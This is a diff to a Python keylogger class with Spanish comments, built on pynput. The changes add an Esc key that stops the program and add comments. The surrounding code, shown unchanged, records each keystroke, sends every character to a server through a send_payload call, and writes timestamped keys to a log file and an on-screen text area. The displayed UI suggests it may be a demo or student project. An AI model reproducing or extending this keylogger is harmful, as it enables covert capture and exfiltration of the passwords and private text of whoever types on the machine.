@@ -109,6 +109,8 @@ class KeyLogger:
         # Listener basado en pynput que coloca eventos en la cola
         def on_press(key):
             try:
+                if key == keyboard.Key.esc:
+                    event_q.put(("__EXIT__", "")) #Envia a la cola el mensaje de EXIT
                 if hasattr(key, "char") and key.char is not None:
                     rep = key.char
                 else:
@@ -116,8 +118,8 @@ class KeyLogger:
             except Exception:
                 rep = f"[{key}]"
             timestamp = datetime.now().isoformat()
-            self.server.send_payload(rep)
-            event_q.put((timestamp, rep))
+            self.server.send_payload(rep) #Envia al servidor el caracter
+            event_q.put((timestamp, rep)) #Envia a la cola el caracter
             try:
                 with open(self.logfile, "a", encoding="utf-8") as f:
                     f.write(f"{timestamp}\t{rep}\n")
@@ -134,8 +136,7 @@ class KeyLogger:
                 # stop listener
                 listener.stop()
         except Exception as e:
-            # enviar error a la cola para mostrar en UI
-            event_q.put(("__ERROR__", str(e)))
+            event_q.put(("__ERROR__", str(e))) #Envia a la cola el mensaje de ERROR
 
     def stop_listening(self):
         if not self.listening:
@@ -158,6 +159,9 @@ class KeyLogger:
             if item[0] == "__ERROR__":
                 self.text_area.insert("end", f"[ERROR LISTENER] {item[1]}\n")
                 continue
+            if item[0] == "__EXIT__":
+                self.on_exit()
+                return processed
             ts_iso, rep = item
             try:
                 ts = datetime.fromisoformat(ts_iso)
